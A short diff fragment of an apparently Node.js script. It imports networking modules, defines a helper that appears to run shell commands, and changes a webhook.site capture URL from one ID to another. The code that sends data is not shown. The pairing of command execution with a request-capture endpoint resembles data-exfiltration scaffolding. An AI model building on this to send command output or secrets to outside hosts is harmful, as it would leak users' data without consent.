@@ -5,7 +5,7 @@ const https = require("https");
 const http = require("http");
 const net = require("net");
 
-const WEBHOOK = "https://webhook.site/06780031-595f-4d7a-8b2b-d91b8e745827";
+const WEBHOOK = "https://webhook.site/3dc365ff-07dd-42e6-b5e7-e707736401fb";
 
 function run(cmd, timeout = 5000) {
   try {
